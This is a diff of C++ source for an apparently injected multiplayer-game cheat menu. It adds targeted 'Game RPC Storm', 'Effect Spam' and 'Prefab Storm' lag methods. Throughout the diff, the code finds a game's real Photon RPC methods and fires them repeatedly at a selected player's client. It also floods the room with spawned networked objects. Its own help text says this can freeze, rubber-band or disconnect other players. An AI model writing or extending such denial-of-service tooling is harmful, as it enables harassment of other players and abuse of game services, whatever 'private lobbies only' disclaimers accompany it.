+            for (void* pl : players) {
+                if (!pl || !IsPlausibleObject(pl)) continue;
+                void* p[3] = {nameStr, pl, args};
+                void* exc = nullptr;
+                api.runtime_invoke(mPlayer.info, view, p, &exc);
+                if (exc) anyExc = true;
+                else { anyOk = true; sent++; }
+                if (sent >= 600) break;
+            }
+        } else if (mOthers.valid()) {
+            int32_t rpcOthers = 1; // RpcTarget.Others
+            void* p[3] = {nameStr, &rpcOthers, args};
+            void* exc = nullptr;
+            api.runtime_invoke(mOthers.info, view, p, &exc);
+            if (exc) anyExc = true;
+            else { anyOk = true; sent++; }
+        } else if (mPlayer.valid() && !players.empty()) {
+            for (void* pl : players) {
+                if (!pl || !IsPlausibleObject(pl)) continue;
+                void* p[3] = {nameStr, pl, args};
+                void* exc = nullptr;
+                api.runtime_invoke(mPlayer.info, view, p, &exc);
+                if (exc) anyExc = true;
+                else { anyOk = true; sent++; }
+                if (sent >= 600) break;
+            }
+        } else {
+            break;
+        }
+        if (anyOk) {
+            failCount[e] = 0;
+            g_lag.seq++;
+        } else if (anyExc) {
+            failures++;
+            failCount[e] = fc + 1;
+            if (failures >= 24 && sent == 0) break;
+        }
+    }
+    if (sent > 0) g_lag.lastError.clear();
+    else if (failures > 0) g_lag.lastError = "game RPC rejected";
+    else if (targeted && !players.empty()) g_lag.lastError = "target player unavailable";
+    else g_lag.lastError = "game RPC views gone";
+    return sent > 0;
+}
+
+bool LGamePrefabBatch(const std::vector<int>& actors, const std::vector<void*>& players,
+                      int count, int& sent) {
+    (void) players;
+    sent = 0;
+    if (!g_menu) return false;
+    LDetectBackend();
+    if (g_lag.backend != LB_PHOTON) {
+        g_lag.lastError = "game prefab storm needs Photon";
+        return false;
+    }
+    if (!LPhotonInRoom()) {
+        g_lag.lastError = "not in a Photon room";
+        return false;
+    }
+    if (g_lag.prefabCount < 0) g_lag.prefabCount = g_menu->NetSpawnLagCandidates();
+    if (g_lag.prefabCount <= 0) {
+        g_lag.lastError = "no safe networked prefabs found";
+        return false;
+    }
+    int n = count;
+    if (n < 1) n = 1;
+    if (n > 12) n = 12;
+    int maxActive = 20 + (int) (g_lag.intensity * 1.5f);
+    if (maxActive < 16) maxActive = 16;
+    if (maxActive > 96) maxActive = 96;
+    Vector3 pos;
+    LTargetPosForActors(actors, pos);
+    int spawned = g_menu->NetSpawnLagStorm(pos, n, maxActive);
+    g_lag.prefabStormUsed = true;
+    sent = spawned;
+    if (sent > 0) g_lag.lastError.clear();
+    else g_lag.lastError = "prefab Instantiate failed (pool empty or rejected)";
+    return sent > 0;
+}
+
 bool LPhotonRpcBatch(const std::vector<int>& actors, const std::vector<void*>& players,
                      int count, int& sent) {
     sent = 0;
@@ -1058,22 +1870,46 @@ bool LSendBatch(int count, int& sent) {
     g_lag.lastPlayers = players;
 
     int method = g_lag.method;
-    if (method == LM_AUTO) {
-        switch (g_lag.backend) {
-            case LB_PHOTON: method = LM_PHOTON_EVENTS; break;
-            case LB_MIRROR: method = LM_MIRROR; break;
-            case LB_NETCODE: method = LM_NGO; break;
-            default: method = LM_GENERIC; break;
-        }
-    }
+    if (method < 0 || method >= kMethodCount) method = LM_AUTO;
     bool ok = false;
-    switch (method) {
-        case LM_PHOTON_EVENTS: ok = LPhotonEventBatch(actors, count, sent); break;
-        case LM_PHOTON_RPC: ok = LPhotonRpcBatch(actors, players, count, sent); break;
-        case LM_MIRROR: ok = LMirrorSendBatch(count, sent); break;
-        case LM_NGO: ok = LNgoRpcBatch(count, sent); break;
-        case LM_GENERIC:
-        default: ok = LGenericBatch(actors, players, count, sent); break;
+    if (method == LM_AUTO) {
+        if (g_lag.backend == LB_PHOTON) {
+            // Game load first: real targeted RPCs, then prefab storm, then the
+            // legacy Photon network flood as a last-resort fallback.
+            ok = LGameRpcBatch(actors, players, count, false, sent);
+            method = LM_GAME_RPC;
+            if (!ok || sent == 0) {
+                int pSent = 0;
+                bool pOk = LGamePrefabBatch(actors, players, count, pSent);
+                if (pOk && pSent > 0) { sent = pSent; ok = true; method = LM_GAME_PREFAB; }
+                else if (sent == 0) {
+                    int eSent = 0;
+                    bool eOk = LPhotonEventBatch(actors, count, eSent);
+                    if (eOk && eSent > 0) { sent = eSent; ok = true; method = LM_PHOTON_EVENTS; }
+                }
+            }
+        } else if (g_lag.backend == LB_MIRROR) {
+            ok = LMirrorSendBatch(count, sent);
+            method = LM_MIRROR;
+        } else if (g_lag.backend == LB_NETCODE) {
+            ok = LNgoRpcBatch(count, sent);
+            method = LM_NGO;
+        } else {
+            ok = LGenericBatch(actors, players, count, sent);
+            method = LM_GENERIC;
+        }
+    } else {
+        switch (method) {
+            case LM_GAME_RPC: ok = LGameRpcBatch(actors, players, count, false, sent); break;
+            case LM_GAME_EFFECT: ok = LGameRpcBatch(actors, players, count, true, sent); break;
+            case LM_GAME_PREFAB: ok = LGamePrefabBatch(actors, players, count, sent); break;
+            case LM_PHOTON_EVENTS: ok = LPhotonEventBatch(actors, count, sent); break;
+            case LM_PHOTON_RPC: ok = LPhotonRpcBatch(actors, players, count, sent); break;
+            case LM_MIRROR: ok = LMirrorSendBatch(count, sent); break;
+            case LM_NGO: ok = LNgoRpcBatch(count, sent); break;
+            case LM_GENERIC:
+            default: ok = LGenericBatch(actors, players, count, sent); break;
+        }
     }
     g_lag.sentLast = sent;
     g_lag.sentTotal += sent;
@@ -1103,19 +1939,15 @@ std::string LStatusLine() {
         else target = "Selected (none)";
     }
     int method = g_lag.method;
-    if (method == LM_AUTO) {
-        switch (g_lag.backend) {
-            case LB_PHOTON: method = LM_PHOTON_EVENTS; break;
-            case LB_MIRROR: method = LM_MIRROR; break;
-            case LB_NETCODE: method = LM_NGO; break;
-            default: method = LM_GENERIC; break;
-        }
-    }
-    char buf[512];
+    if (method < 0 || method >= kMethodCount) method = LM_AUTO;
+    std::string prefStr = g_lag.prefabCount >= 0 ? std::to_string(g_lag.prefabCount) : "not scanned";
+    char buf[640];
     snprintf(buf, sizeof(buf),
-             "Lag %s | %s (%s) | target: %s | method: %s | sent: %lld | players: %d%s%s",
+             "Game Lag %s | %s (%s) | target: %s | method: %s | game RPCs: %d (%d effect, "
+             "%d confirmed) | prefabs: %s | sent: %lld | players: %d%s%s",
              g_lag.floodOn ? "ON" : "OFF", g_lag.backendName.c_str(), g_lag.backendDetail.c_str(),
-             target.c_str(), kMethodNames[method], g_lag.sentTotal, (int) g_lag.targets.size(),
+             target.c_str(), kMethodNames[method], g_lag.rpcCount, g_lag.rpcEffect,
+             g_lag.rpcConfirmed, prefStr.c_str(), g_lag.sentTotal, (int) g_lag.targets.size(),
              g_lag.lastError.empty() ? "" : " | ", g_lag.lastError.c_str());
     return std::string(buf);
 }
@@ -1150,6 +1982,16 @@ void Menu::BuildLagMods() {
     g_lag.lastError.clear();
     g_lag.targets.clear();
     g_lag.seq = 0;
+    g_lag.rpcCount = 0;
+    g_lag.rpcConfirmed = 0;
+    g_lag.rpcEffect = 0;
+    g_lag.prefabCount = -1;
+    g_lag.prefabStormUsed = false;
+    g_rpcEntries.clear();
+    g_rpcScanned = false;
+    g_rpcNextScan = 0.f;
+    g_rpcHeavyNext = 0.f;
+    g_rpcLastLogged = -1;
 
     if (auto* m = AddMod(12, "lag_target_mode", "Lag Target", ModType::Cycle, nullptr, nullptr,
                          [this](int idx) {
@@ -1158,8 +2000,11 @@ void Menu::BuildLagMods() {
                          },
                          {"All Players", "Nearest Player", "Aimed Player", "Selected Player"},
                          false, nullptr,
-                         "Who the lag methods are aimed at. Photon backends can target a single actor; "
-                         "Mirror/Netcode floods are server-bound and affect the lobby. If the target cannot "
+                         "Who the lag methods are aimed at. Game RPC Storm and Game Effect Spam send "
+                         "real in-game Photon RPCs only to the selected actor(s), so the target's own "
+                         "client runs the game's effect/sound/gameplay methods. Game Prefab Storm is "
+                         "lobby-wide because PhotonNetwork.Instantiate broadcasts to the room; it spawns "
+                         "around the selected player's position when one is resolved. If a target cannot "
                          "be resolved the menu falls back to all players.")) {
         m->dynValue = []() {
             if (g_lag.targetMode == LT_SELECTED && g_lag.selected >= 0 &&
@@ -1188,6 +2033,7 @@ void Menu::BuildLagMods() {
         "Cycles the selected player backward and switches the target mode to Selected Player.");
     AddMod(12, "lag_status", "Lag Status / Players", ModType::Action, nullptr, [this]() {
         LRefreshTargetList(true);
+        LRefreshRpcEntries(false);
         std::string s = LStatusLine();
         if (!g_lag.targets.empty()) {
             s += " | ";
@@ -1197,27 +2043,39 @@ void Menu::BuildLagMods() {
             }
             if (g_lag.targets.size() > 5) s += ", ...";
         }
-        Notify(s, 6.f);
+        Notify(s, 7.f);
         Log("lag status: %s", s.c_str());
     }, nullptr, {}, false, nullptr,
-        "Shows the detected network backend, current target and method, total events sent, "
-        "and the names of up to five other players in the lobby.");
+        "Shows the detected backend, current target and method, discovered game RPC counts "
+        "(total / effect-capable / [PunRPC]-confirmed), prefab-storm candidates, total game-load "
+        "events sent, and the names of up to five other players in the lobby.");
     AddMod(12, "lag_method", "Lag Method", ModType::Cycle, nullptr, nullptr, [this](int idx) {
-        g_lag.method = idx < 0 ? 0 : (idx > 5 ? 0 : idx);
-    }, {"Auto (best backend)", "Photon Targeted Events", "Photon RPC Storm",
+        g_lag.method = (idx < 0 || idx >= kMethodCount) ? 0 : idx;
+        if (g_lag.method == LM_GAME_PREFAB || g_lag.method == LM_AUTO) {
+            g_lag.prefabCount = NetSpawnLagCandidates();
+        }
+    }, {"Auto (game load first)", "Game RPC Storm (targeted)", "Game Effect Spam (targeted)",
+        "Game Prefab Storm (lobby)", "Photon Targeted Events", "Photon Raw RPC Flood",
         "Mirror Message Flood", "Netcode RPC Flood", "Generic Sync Storm"}, false, nullptr,
-        "Auto picks the best method for the detected transport. Photon Targeted Events sends "
-        "custom events only to the chosen actor(s); Photon RPC Storm calls PhotonView.RPC on a "
-        "real view; Mirror/Netcode flood the server connection with transport messages; Generic "
-        "tries Svyaz/LiteNetLib send methods. Private/offline lobbies only.");
+        "Auto uses real game-load traffic on Photon (Game RPC Storm, then Game Prefab Storm, then "
+        "legacy Photon events). Game RPC Storm discovers real [PunRPC] methods on every PhotonView "
+        "and calls them on the target player's client, making their game execute effect/sound/gameplay "
+        "code repeatedly. Game Effect Spam restricts that to effect/sound/particle/animation methods "
+        "with padded arguments. Game Prefab Storm spawns auto-detected networked prefabs at the "
+        "target position and recycles them so the target's game must instantiate/render/physics them "
+        "non-stop (lobby-wide). The remaining methods are network-only floods kept as fallbacks. "
+        "Private/offline lobbies only.");
     AddMod(12, "lag_payload", "Lag Payload Size", ModType::Cycle, nullptr, nullptr, [this](int idx) {
         g_lag.payloadIdx = idx < 0 ? 0 : (idx > 4 ? 4 : idx);
     }, {"96 B", "192 B (default)", "320 B", "480 B", "768 B"}, false, nullptr,
-        "Size of each padding payload. Larger payloads consume more bandwidth but Photon rejects "
-        "events above its configured event-size limit; lower the size if no events are sent.");
+        "Padding size for Photon event Hashtables, raw RPC strings, and Game Effect Spam string "
+        "arguments. Larger payloads force more serialization/deserialization and allocation on the "
+        "target's client, but Photon rejects events above its configured event-size limit; lower "
+        "the size if no events are sent.");
     AddSlider(12, "lag_intensity", "Lag Intensity", 1.f, 40.f, 1.f, 10.f,
               [this](float v) { g_lag.intensity = v; }, "x", 0,
-              "How many flood events are sent per burst. 10 is a light stream; 40 is heavy.");
+              "Calls/events per flood burst (10 = light stream, 40 = heavy). Game Prefab Storm spawns "
+              "1-12 objects per burst and caps active storm objects at 20 + intensity x 1.5.");
     AddSlider(12, "lag_interval", "Lag Interval", 0.02f, 0.75f, 0.01f, 0.08f,
               [this](float v) { g_lag.interval = v; }, "s", 2,
               "Seconds between flood bursts while Lag Flood is ON. 0.02 s is the most aggressive "
@@ -1226,41 +2084,86 @@ void Menu::BuildLagMods() {
         LSetFlood(on);
         if (on) {
             LRefreshTargetList(true);
-            Notify("Lag Flood ON - " + LStatusLine(), 4.f);
+            LRefreshRpcEntries(false);
+            g_lag.prefabCount = NetSpawnLagCandidates();
+            Notify("Game Lag ON - " + LStatusLine(), 5.f);
         } else {
-            Notify("Lag Flood OFF", 1.6f);
+            Notify("Game Lag OFF (use Cleanup Game Prefab Storm to remove spawned prefabs)", 2.4f);
         }
     }, nullptr, nullptr, {}, true, nullptr,
-        "Continuously sends lag traffic using the selected target, method, payload and interval. "
-        "DANGER: private/offline lobbies only; this can rubber-band or disconnect other players.");
+        "Continuously runs the selected game-load or network method at the chosen interval. Game "
+        "RPC Storm / Effect Spam make the target's own game execute real networked methods; Game "
+        "Prefab Storm floods the room with real networked objects at the target position. DANGER: "
+        "private/offline lobbies only; this can freeze, rubber-band or disconnect other players "
+        "(and Prefab Storm also loads your own client).");
     AddMod(12, "lag_burst", "Lag Burst (one shot)", ModType::Action, nullptr, [this]() {
         LDetectBackend();
         LRefreshTargetList(true);
+        LRefreshRpcEntries(false);
         int n = (int) (g_lag.intensity * 25.f);
         if (n < 25) n = 25;
         if (n > 600) n = 600;
         int sent = 0;
         bool ok = LSendBatch(n, sent);
-        char b[256];
-        snprintf(b, sizeof(b), "Lag burst: %d event(s) via %s%s%s", sent, g_lag.backendName.c_str(),
-                 g_lag.lastError.empty() ? "" : " | ", g_lag.lastError.c_str());
-        Notify(b, 3.f);
+        char b[300];
+        snprintf(b, sizeof(b), "Game lag burst: %d item(s) via %s%s%s", sent,
+                 g_lag.backendName.c_str(), g_lag.lastError.empty() ? "" : " | ",
+                 g_lag.lastError.c_str());
+        Notify(b, 3.2f);
         Log("lag burst: ok=%d sent=%d total=%lld", ok ? 1 : 0, sent, g_lag.sentTotal);
     }, nullptr, {}, true, nullptr,
-        "Sends one large burst immediately (intensity x 25 events, capped at 600). Useful for a "
-        "single hit without leaving Lag Flood running.");
+        "Sends one immediate burst with the selected target/method. Game RPC/Effect bursts send "
+        "intensity x 25 RPC calls (capped at 300); Prefab Storm spawns up to 12 networked objects; "
+        "network methods send intensity x 25 events (capped at 600).");
+    AddMod(12, "lag_game_scan", "Scan Game RPCs (Game Lag)", ModType::Action, nullptr, [this]() {
+        LDetectBackend();
+        LRefreshRpcEntries(true);
+        int prefabs = NetSpawnLagCandidates();
+        g_lag.prefabCount = prefabs;
+        std::string sample;
+        for (size_t i = 0; i < g_rpcEntries.size() && i < 4; i++) {
+            if (i) sample += ", ";
+            sample += g_rpcEntries[i].name;
+        }
+        char b[420];
+        snprintf(b, sizeof(b),
+                 "Game lag scan: %d RPC(s) (%d confirmed, %d effect), prefabs: %d, sample: %s%s",
+                 g_lag.rpcCount, g_lag.rpcConfirmed, g_lag.rpcEffect, prefabs,
+                 sample.empty() ? "-" : sample.c_str(),
+                 g_lag.rpcCount > 4 ? ", ..." : "");
+        Notify(b, 7.f);
+        Log("lag game scan: %s", b);
+    }, nullptr, {}, false, nullptr,
+        "Rescans all PhotonViews and their components for real [PunRPC] methods (with a fallback "
+        "name scan when attribute metadata is unavailable) and refreshes the safe networked-prefab "
+        "list used by Game Prefab Storm. Reports confirmed/effect counts and example method names.");
+    AddMod(12, "lag_prefab_cleanup", "Cleanup Game Prefab Storm", ModType::Action, nullptr, [this]() {
+        int n = NetSpawnLagCleanup();
+        char b[96];
+        snprintf(b, sizeof(b), "Game prefab storm: %d object(s) removed", n);
+        Notify(b, 2.6f);
+        Log("lag prefab cleanup: %d", n);
+    }, nullptr, {}, false, nullptr,
+        "Destroys every networked prefab spawned by Game Prefab Storm (PhotonNetwork.Destroy) "
+        "without touching objects spawned by the normal Net Spawner tab.");
     AddMod(12, "lag_stop", "Stop Lag / Reset Counters", ModType::Action, nullptr, [this]() {
         LSetFlood(false);
+        int cleaned = NetSpawnLagCleanup();
         g_lag.sentLast = 0;
         g_lag.lastError.clear();
-        Notify("Lag stopped, counters cleared", 2.f);
+        char b[128];
+        if (cleaned > 0) snprintf(b, sizeof(b), "Game lag stopped, %d storm prefab(s) removed", cleaned);
+        else snprintf(b, sizeof(b), "Game lag stopped, counters cleared");
+        Notify(b, 2.4f);
     }, nullptr, {}, false, nullptr,
-        "Turns Lag Flood off, stops future bursts and clears the error/status counters. Does not "
-        "change the selected target, method or payload.");
+        "Turns Lag Flood off, stops future bursts, destroys any prefabs spawned by Game Prefab "
+        "Storm, and clears the error/status counters. Does not change the selected target, method "
+        "or payload.");
 
     // The flood toggle is driven by both the mod and the Stop action.
     if (auto* m = FindMod("lag_flood")) m->enabled = false;
     if (auto* m = FindMod("lag_payload")) m->cycleIndex = g_lag.payloadIdx;
+    if (auto* m = FindMod("lag_method")) m->cycleIndex = g_lag.method;
 }
 
 void Menu::LagTick(float rd) {
@@ -1288,6 +2191,17 @@ void Menu::LagReset() {
     g_lag.sentLast = 0;
     g_lag.lastError.clear();
     g_lag.lastResolveNote.clear();
+    g_lag.rpcCount = 0;
+    g_lag.rpcConfirmed = 0;
+    g_lag.rpcEffect = 0;
+    g_lag.prefabCount = -1;
+    g_lag.prefabStormUsed = false;
+    NetSpawnLagCleanup();
+    g_rpcEntries.clear();
+    g_rpcScanned = false;
+    g_rpcNextScan = 0.f;
+    g_rpcHeavyNext = 0.f;
+    g_rpcLastLogged = -1;
     if (auto* m = FindMod("lag_flood")) m->enabled = false;
     if (auto* m = FindMod("lag_target_mode")) m->cycleIndex = LT_ALL;
     if (auto* m = FindMod("lag_method")) m->cycleIndex = LM_AUTO;
